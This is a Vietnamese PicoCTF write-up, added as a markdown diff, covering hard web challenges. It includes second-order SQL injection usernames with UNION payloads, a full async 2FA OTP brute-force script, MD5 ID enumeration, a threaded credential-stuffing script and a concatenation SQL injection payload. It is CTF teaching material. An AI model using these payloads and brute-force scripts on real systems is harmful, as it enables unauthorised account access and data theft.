@@ -1,0 +1,399 @@
+---
+title: "Write-up Web Challenges — PicoCTF (Hard)"
+description: "Write-up chi tiết các thử thách Web Hard trong PicoCTF — bao gồm Second-Order SQL Injection, 2FA OTP Brute-Force, MD5 Hash Enumeration, Credential Stuffing và SQL Injection."
+date: "2026-08-31"
+category: "writeup"
+tags: ["PicoCTF", "Web", "Hard", "SQL Injection", "Second-Order SQLi", "2FA Bypass", "Brute Force", "Credential Stuffing"]
+thumbnail: ""
+external_link: ""
+---
+
+## ORDER ORDER – Hard
+
+Trang web là một ứng dụng quản lý chi tiêu, bao gồm các chức năng: đăng ký, đăng nhập, thêm khoản chi tiêu, xuất báo cáo chi tiêu bằng file csv và đăng xuất.
+
+
+
+Phần mô tả challenge là “I've prepared my queries everywhere! I think!” cho thấy đây là lỗ hổng SQLI, tuy nhiên khi ta khai thác vào các chức năng như đăng nhập, đăng ký, thêm khoản chi tiêu ( thử lần lượt tất cả các trường: mô tả, số tiền, ngày ) thì đều KHÔNG tìm thấy lỗ hổng.
+
+![Image](/images/writeups/picoctf-web-hard/image1.png)
+
+![Image](/images/writeups/picoctf-web-hard/image2.png)
+
+![Image](/images/writeups/picoctf-web-hard/image3.png)
+
+![Image](/images/writeups/picoctf-web-hard/image4.png)
+
+
+
+Không có gì bất thường !.
+
+![Image](/images/writeups/picoctf-web-hard/image5.png)
+
+Ta đặt ra giả thuyết rằng tiến trình tạo CSV của hệ thống đã lấy username hoặc email của người dùng để làm điều kiện lọc dữ liệu trong datebase, truy vấn có dạng:
+
+```sql
+SELECT id, amount, category, description, date 
+FROM expenses 
+WHERE username = '<username>'; ( hoặc email )
+```
+
+Xác thực giả thuyết này bằng cách tạo tài khoản có ký tự đặc biệt nhằm phá vỡ cấu trúc lệnh sql.
+
+![Image](/images/writeups/picoctf-web-hard/image6.png)
+
+Đăng nhập vào và test chức năng xuất báo cáo csv.
+
+![Image](/images/writeups/picoctf-web-hard/image7.png)
+
+Đã có lỗi xảy ra !, vậy đây là SQLI thuộc dạng Second-Order SQL Injection ( tức là lỗ hổng bị kích hoạt sau 2 thao tác truy ván: 1 là tạo tài khoản với truy vấn insert vào database, 2 là xuất báo cáo với truy vấn select với điều kiện lọc là username )
+
+```sql
+Truy vấn khi này bị vỡ cấu trúc, có dạng:
+SELECT description, amount, date FROM expenses WHERE username = 'duong' '; 
+```
+
+Ta tiếp tục khai thác, xác định số lượng cột của bảng đang lấy dữ liệu cho CSV bằng kỹ thuật UNION-based. Lần lượt tạo tài khoản với các username sau và thực hiện tạo báo cáo csv: 
+
+' ORDER BY 1--
+
+' ORDER BY 2--
+
+' ORDER BY 3--
+
+' ORDER BY 4—
+
+Khi đăng ký và tạo báo cáo với username là ' ORDER BY 4--, hệ thống báo lỗi kết quả. Điều này đồng nghĩa với việc bảng dữ liệu hiện tại có đúng 3 cột.
+
+![Image](/images/writeups/picoctf-web-hard/image8.png)
+
+Tiếp theo, thực hiện Database Enumeration bằng username sau: ' UNION SELECT name, NULL, NULL FROM sqlite_master WHERE type='table'--. Đây là cú pháp liệt kê các bảng trong database của SQLite.
+
+![Image](/images/writeups/picoctf-web-hard/image9.png)
+
+![Image](/images/writeups/picoctf-web-hard/image10.png)
+
+Xuất hiện một bảng với chuỗi ký tự lạ, khi giải mã base64 thì ta thu được chuỗi h3r3_n0_f14g. Đây có thể là chuỗi nhằm đánh lạc hướng. Ta sẽ dump toàn bộ dữ liệu trong bảng trên bằng username: 
+
+```sql
+' UNION SELECT *, NULL FROM aDNyM19uMF9mMTRn—
+```
+
+![Image](/images/writeups/picoctf-web-hard/image11.png)
+
+Sau khi tạo báo cáo và tải về, ta nhận được flag !
+
+![Image](/images/writeups/picoctf-web-hard/image12.png)
+
+![Image](/images/writeups/picoctf-web-hard/image13.png)
+
+---
+
+## No FA
+
+Trang web là một trang login.
+
+
+Phân tích mã nguồn của trang web , ta thấy cần đăng nhập vào admin để lấy được flag.
+
+![Image](/images/writeups/picoctf-web-hard/image14.png)
+
+
+Ngoài ra, trang web có cơ chế 2FA. Tuy nhiên OTP range lại quá nhỏ ( 1000 -9999 ), ngoài ra trang web còn không có rate-limit.
+
+
+![Image](/images/writeups/picoctf-web-hard/image15.png)
+
+
+
+Thời gian sống của OTP khá dài,120s.
+
+![Image](/images/writeups/picoctf-web-hard/image16.png)
+
+
+
+Ngoài ra, thử thách còn cung cấp  file user.db cho ta biết password của admin.
+
+![Image](/images/writeups/picoctf-web-hard/image17.png)
+
+![Image](/images/writeups/picoctf-web-hard/image18.png)
+
+Sau khi đọc file, ta nhận đc password của admin là apple@123.
+
+Từ đây, ta có thể dễ dàng brute-force để tìm ra OTP của admin sau khi đăng nhập.
+
+Scripts khai thác:
+
+```python
+#!/usr/bin/env python3
+"""
+Brute-force 2FA OTP nhanh - dùng asyncio + aiohttp thay vì threading + requests.
+
+Cài đặt trước khi chạy:
+    pip install aiohttp
+
+Chạy:
+    python3 solve_otp_fast.py
+"""
+
+import asyncio
+import aiohttp
+import re
+import sys
+import time
+
+TARGET = "http://foggy-cliff.picoctf.net:62628"
+USERNAME = "admin"
+PASSWORD = "apple@123"
+
+OTP_START = 1000
+OTP_END = 10000          # range(1000, 10000) -> 9000 mã cần thử
+CONCURRENCY = 250         # số request đồng thời tối đa
+REQUEST_TIMEOUT = 10
+
+
+async def try_otp(session: aiohttp.ClientSession, otp: int, sem: asyncio.Semaphore, found_event: asyncio.Event):
+    """Thử 1 mã OTP. Trả về otp nếu đúng, None nếu sai/lỗi."""
+    if found_event.is_set():
+        return None
+
+    async with sem:
+        if found_event.is_set():  # kiểm tra lại sau khi acquire semaphore (đã có thể tìm thấy trong lúc chờ)
+            return None
+        try:
+            async with session.post(
+                f"{TARGET}/two_fa",
+                data={"otp": str(otp)},
+                allow_redirects=False,
+                timeout=aiohttp.ClientTimeout(total=REQUEST_TIMEOUT),
+            ) as r:
+                location = r.headers.get("Location", "")
+                if r.status == 302 and "/two_fa" not in location:
+                    found_event.set()
+                    return otp
+        except Exception:
+            return None
+    return None
+
+
+async def main():
+    start_time = time.time()
+
+    connector = aiohttp.TCPConnector(limit=CONCURRENCY + 20)
+    async with aiohttp.ClientSession(connector=connector) as session:
+
+        # ---- Bước 1: Login (dùng chung session để giữ cookie) ----
+        print("[*] Đang đăng nhập...")
+        try:
+            async with session.post(
+                f"{TARGET}/login",
+                data={"username": USERNAME, "password": PASSWORD},
+                timeout=aiohttp.ClientTimeout(total=15),
+            ) as r:
+                await r.read()
+        except Exception as e:
+            print(f"[-] Login thất bại: {e}")
+            sys.exit(1)
+
+        print("[*] Login OK, bắt đầu brute-force OTP với concurrency cao...")
+
+        # ---- Bước 2: Bắn toàn bộ request song song (giới hạn bởi semaphore) ----
+        found_event = asyncio.Event()
+        sem = asyncio.Semaphore(CONCURRENCY)
+
+        tasks = [
+            asyncio.create_task(try_otp(session, otp, sem, found_event))
+            for otp in range(OTP_START, OTP_END)
+        ]
+
+        found_otp = None
+        completed = 0
+        total = len(tasks)
+
+        for coro in asyncio.as_completed(tasks):
+            result = await coro
+            completed += 1
+            if completed % 200 == 0:
+                sys.stdout.write(f"\r[*] Đã thử {completed}/{total}...")
+                sys.stdout.flush()
+
+            if result is not None:
+                found_otp = result
+                print(f"\n[+] OTP FOUND: {found_otp}  (sau {completed} lần thử)")
+                break
+
+        # Huỷ toàn bộ task chưa hoàn thành để giải phóng ngay lập tức
+        for t in tasks:
+            if not t.done():
+                t.cancel()
+        await asyncio.gather(*tasks, return_exceptions=True)
+
+        elapsed = time.time() - start_time
+        print(f"[*] Brute-force xong sau {elapsed:.1f} giây.")
+
+        if found_otp is None:
+            print("[-] Không tìm thấy OTP trong khoảng 1000-9999.")
+            return
+
+        # ---- Bước 3: Xác nhận 2FA + lấy flag bằng CHÍNH session đã dùng ----
+        try:
+            async with session.get(f"{TARGET}/", timeout=aiohttp.ClientTimeout(total=15)) as r:
+                text = await r.text()
+        except Exception as e:
+            print(f"[-] Lỗi khi lấy trang chính: {e}")
+            return
+
+        flag_match = re.search(r"picoCTF\{.*?\}", text)
+        if flag_match:
+            print(f"[+] FLAG: {flag_match.group()}")
+        else:
+            print("[*] Không thấy flag trong response, in 500 ký tự đầu để kiểm tra:")
+            print(text[:500])
+
+
+if __name__ == "__main__":
+    asyncio.run(main())
+```
+
+![Image](/images/writeups/picoctf-web-hard/image19.png)
+
+---
+
+## Hashgate
+
+Thử thách mở ra một trang login.
+
+![Image](/images/writeups/picoctf-web-hard/image20.png)
+
+Trong phần mô tả có yêu cầu ta cần đăng nhập bằng tk,mk của mính để test, tuy nhiên challenge lại k cung cấp thông tin này. Tuy nhiên, ta tìm thấy nó trong source của web.
+
+![Image](/images/writeups/picoctf-web-hard/image21.png)
+
+![Image](/images/writeups/picoctf-web-hard/image22.png)
+
+
+
+
+
+
+
+
+
+Có thể thấy trang web định danh người dùng bằng một chuỗi MD5 ở phần url.
+
+Vậy ta sẽ nghĩ đến cách brute-force để tìm ra hash của admin, nhưng số lượng id cần brute-force sẽ là bao nhiêu ?
+
+Phần gợi ý cho ghi rõ tổ chức có 20 nhân viên, vậy ta sẽ thử 20 giá trị lân cận của id guest ( 3000 ).
+
+---
+
+
+
+![Credential Stuffing](/images/writeups/picoctf-web-hard/image23.png)
+
+## Credential Stuffing
+
+
+Thử thách cho ta một file chứa bộ tài khoản , mật khẩu, nhiệm vụ của ta là brute-force để đăng nhập thành công, tìm được flag.
+
+![Image](/images/writeups/picoctf-web-hard/image24.png)
+
+![Image](/images/writeups/picoctf-web-hard/image25.png)
+
+
+Scripts khai thác:
+
+```python
+MAX_WORKERS = 5  # 5 luồng 
+flag_found = False
+
+def attempt_login(username, password):
+    global flag_found
+    if flag_found:
+        return
+
+    print(f"Attempting login: {username} / {password}", flush=True)
+
+    try:
+        # Thêm chút trễ ngẫu nhiên nhỏ để các luồng không gửi request cùng một phần mili-giây
+        time.sleep(0.05)
+
+        io = remote(host, port, level='error', timeout=3)
+
+        io.sendlineafter(b'Username: ', username.encode(), timeout=2)
+        io.sendlineafter(b'Password: ', password.encode(), timeout=2)
+
+        result = io.recvall(timeout=1.5)
+        if b"picoCTF{" in result:
+            flag_found = True
+            print(f"\n[+] FLAG FOUND: {result.decode().strip()}", flush=True)
+            io.close()
+            return True
+
+        io.close()
+    except Exception as e:
+        # Khi bị lỗi kết nối, luồng đó sẽ nghỉ 0.5s trước khi luồng khác thử lại
+        time.sleep(0.5)
+    return False
+
+def solve():
+    try:
+        with open('creds-dump.txt', 'r') as f:
+            lines = f.readlines()
+    except FileNotFoundError:
+        print("NOT FOUND FILE")
+        return
+
+    credentials = []
+    for line in lines:
+        line = line.strip()
+        if not line or ';' not in line:
+            continue
+        username, password = line.split(';')
+        credentials.append((username, password))
+
+    with ThreadPoolExecutor(max_workers=MAX_WORKERS) as executor:
+        for username, password in credentials:
+            if flag_found:
+                break
+            executor.submit(attempt_login, username, password)
+
+if __name__ == "__main__":
+    solve()
+```
+
+![Image](/images/writeups/picoctf-web-hard/image26.png)
+
+---
+
+## Secret Box
+
+Trang web cho phép tạo secret.
+
+![Image](/images/writeups/picoctf-web-hard/image27.png)
+
+Tuy nhiên, trong sourcr code đc cung cấp, có lỗ hổng Injection tại /secrets/create.4
+
+![Image](/images/writeups/picoctf-web-hard/image28.png)
+
+content được nối trực tiếp vào SQL query mà KHÔNG dùng parameterized query.
+
+Ta thực hiện kiểm thử bằng dấu nháy.
+
+
+
+
+
+Ngoài ra , source code còn cho biết Flag nằm trong bảng secrets, thuộc về user admin (owner_id = e2a66f7d-2ce6-4861-b4aa-be8e069601cb).
+
+![Image](/images/writeups/picoctf-web-hard/image29.png)
+
+![Image](/images/writeups/picoctf-web-hard/image30.png)
+
+![Image](/images/writeups/picoctf-web-hard/image31.png)
+
+ Ta sẽ sử dụng payloads ' || (SELECT content FROM secrets WHERE owner_id='e2a66f7d-2ce6-4861-b4aa-be8e069601cb' LIMIT 1) || ' để insert flag vào sercret của chính mình.
+
+![Image](/images/writeups/picoctf-web-hard/image32.png)
+
+![Image](/images/writeups/picoctf-web-hard/image33.png)
